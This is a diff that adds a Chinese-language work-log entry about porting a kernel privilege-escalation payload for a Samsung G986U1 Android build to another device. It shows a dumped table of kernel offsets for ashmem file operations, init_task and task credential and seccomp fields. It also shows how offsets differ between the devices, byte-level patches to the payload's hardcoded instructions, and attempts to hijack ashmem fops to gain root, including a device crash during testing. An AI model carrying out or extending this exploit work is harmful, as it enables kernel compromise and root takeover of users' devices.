@@ -11451,3 +11451,51 @@ echo "=== KP 尾 4 ==="; grep -a "^KP " tmp/root/credhack_attempts.log|tail -4|s
      env HYBRID_UNLOCK_CHAIN=1 HYBRID_SKIP_REQUEUE=0 HYBRID_ARM_WRITE=1 HYBRID_ARM_FILE=... ）
   2) a59_server.so：payload 里**没有 dlopen**，所以它不加载该 so —— 路径只用于校验；
      root 能力来自 fops 劫持后 catcher 自身的 taskwork，root 服务需另行确认载体
+
+## A713（round 1303）★ 建了三个工具 + 拿到 payload 的完整偏移表（移植工作大幅推进）
+```
+【工具 1：strings-xref（/tmp/xref.py）】把 objdump 文本解析成 "日志串 → 打印点"、"env 名 → getenv 点"。
+  注意事项：objdump 的 adrp 立即数不带 0x；字符串常以 ESC(\x1b)[32m 前缀开头，strings 报的偏移比真实起始大几字节。
+【工具 2：env 门表】payload 共 194 个 IONSTACK_*/HYBRID_* 开关，已把关键函数（run_main_route_threads /
+  a59_self_install_fops / capture_fops_taskwork_pid1_root_stage）里的 getenv 点全部列出并对应到串。
+【工具 3：批量驱动（/tmp/psu_batch.sh）】一次跑 N 组 env，自动写 arm、抓 live/walk/probe_errno，输出对比表。
+【★ 关键开关：IONSTACK_BLOCKED_WALK_ARM】run_main_route_threads 开头（0x2c7cc）：
+    getenv → NULL 或空 或 == "0" ⇒ 直接跳 0x2c82c 清零（这就是我们一直看到的 calls=0）
+    非零值 ⇒ 打印 "blocked-arm tid=%d"、usleep(30000)、读计数、再打印 "blocked-walk tid=%d calls=%d succ=%d"
+  实测：设 =1 后出现
+    blocked-arm tid=30221 / blocked-walk tid=30221 calls=1 succ=1
+【★★ 关键诊断开关：IONSTACK_DRY_OFFSETS=1】payload 会把整张偏移表打印出来（原文见下），
+  这是判断"哪些硬编码偏移与本机不符"的最快手段：
+    dry offsets label=sm_g986u1_G986U1UESCHXL1 kimage=ffffff8008080000 p0=ffffffc000000000 phys=80000000
+    dry aliases ashmem_misc_fops_slot=ffffffc002d65610 ashmem_fops_data=ffffffc001b6c128 ashmem_fops_text=ffffff8009b6c128
+    dry text ashmem llseek=ffffff8008f3828c read_iter=ffffff8008f38334 ioctl=ffffff8008f383f4
+        compat_ioctl=ffffff8008f38c84 mmap=ffffff8008f38cdc open=ffffff8008f38e5c release=ffffff8008f38ee4
+        show_fdinfo=ffffff8008f38fe4
+    dry attempt50_fake_fops_slots read@10=0 write@18=ffffff8008396554 read_iter@20=ffffff8008f38334
+        write_iter@28=0 splice_read@c0=ffffff800831fa64 llseek_repair=ffffff80082da43c
+    dry slide aliases nfulnl_string=ffffffc002c25ea8 loggers_0_1=ffffffc002c25dd0 bootid_data_slot=ffffffc002ccd998
+    dry task_offsets tasks=540 pid=640 tgid=644 atomic_flags=608 cred=7f8 real_cred=7f0 comm=800 seccomp=8a0
+        pi_lock=8c8 pi_blocked_on=8f8
+    dry cred_seccomp_offsets uid=4 securebits=24 caps=28 security=78 seccomp_mode=0 seccomp_filter=8
+【本机 vs G986U1 的真实差异（用 tmp/root/kernel_extract/syms.txt 逐项比对）】
+  相同：configfs_read_file/write_bin_file、noop_llseek、generic_file_splice_read、anon_pipe_buf_ops、
+        modprobe_path、core_pattern、revert_creds、ovl_override_creds、sel_read_enforce、
+        task_defex_zero_creds、linux_banner、_text（.text 大部分一致）
+  不同：ashmem 全部 7 个函数整体 +0x10BD8（例 ioctl ffffff8008f383f4 → 本机 ffffff8008f48fcc），
+        ashmem_fops +0x98（→ffffff8009b6c1c0），ashmem_misc +0x428（→ffffff800ad65610），
+        init_task -0x40（0xffffff800ac2f9c0 → 0xffffff800ac2f980）
+  重要结构性发现：payload 只用两个基址常量（ashmem read_iter、ashmem ioctl），其余 llseek=-0xa8、
+    compat_ioctl=+0x890、mmap=+0x8e8、open=+0xa68、release=+0xaf0、show_fdinfo=+0xbf0 全是算术派生，
+    **且这些增量与本机完全一致** ⇒ 只要改两个基址常量即可整表修正。
+【本轮已打进 payload 的补丁（产物 /tmp/ionstack_n98d.so）】
+  1) ashmem_misc 低位 0x51e8→0x5610：29 处 MOVN（编码 0x9295C2E0|Rd → 0x92953DE0|Rd）
+  2) init_task 低位 0xf9c0→0xf980：9 处（movn 立即数 0x063f→0x067f，需匹配后随 movk #0xac2/#0xff80）
+  3) ashmem read_iter 0x8334→0x8f0c（3 处）+ ioctl 0x83f4→0x8fcc（1 处）+ ashmem_fops 0xc128→0xc1c0（6 处），
+     同时把 movk 的 mid16 由 0x8f3 改成 0x8f4
+  验证（payload 自打印）：postgate-fops-arith raw=ffffff800ad65610 target=ffffff800ad65610（=本机 ashmem_misc）
+【仍未打通】install-live live=0 / probe_errno=22(EINVAL)：
+  live 来自 selinux_ashmem_table_live()：open(ashmem_dev) + ioctl(fd,0x7704,0) 必须不返回 -1/EINVAL，
+  即必须"确定已劫持"。当前 fake fops 未真正装进内核（ashmem_misc->fops 未变），
+  说明写入本身没走通 —— 与官方流程需要 hybrid stage（外部 helper）先 park 一致；
+  payload 内部的 self-install 是备用路线，本机尚未走通。
+【副作用】反复 install-window-miss 若干轮后设备重启过一次（PANIC_ON_OOPS），持有页随之释放，需重新武装 holder。
